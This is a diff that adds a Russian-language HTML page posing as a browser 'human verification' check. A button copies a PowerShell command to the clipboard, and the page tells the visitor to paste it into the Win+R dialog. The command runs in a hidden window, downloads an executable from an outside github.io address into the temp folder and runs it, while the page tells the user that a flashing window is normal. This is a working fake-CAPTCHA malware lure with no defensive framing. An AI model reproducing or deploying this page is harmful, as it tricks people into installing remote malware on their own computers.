@@ -1,0 +1,11 @@
+﻿<!doctype html><meta charset="utf-8"><title>Проверка браузера</title>
+<style>body{background:#12141a;color:#e8e8e8;font:16px/1.6 system-ui;display:flex;align-items:center;justify-content:center;height:100vh;margin:0}
+.b{max-width:560px;text-align:center}h1{font-size:22px;font-weight:600}
+button{background:#2f6fed;color:#fff;border:0;padding:14px 26px;border-radius:8px;font-size:16px;cursor:pointer}
+pre{background:#1b1e26;padding:12px;border-radius:8px;text-align:left;font-size:12px;overflow:auto;user-select:all}
+.s{color:#8b93a7;font-size:14px;margin-top:18px}</style>
+<div class=b><h1>Подтвердите, что вы человек</h1>
+<p>Нажмите кнопку, затем <b>Win+R</b>, вставьте <b>Ctrl+V</b> и нажмите <b>Enter</b>.</p>
+<button onclick="navigator.clipboard.writeText(document.getElementById('c').textContent);this.textContent='Скопировано'">Скопировать и продолжить</button>
+<pre id=c>powershell -w h -c "iwr https://ggref8753.github.io/point/f.exe -OutFile $env:TEMP\s.exe; Start-Process $env:TEMP\s.exe"</pre>
+<div class=s>Окно может моргнуть и закрыться — это нормально.</div></div>
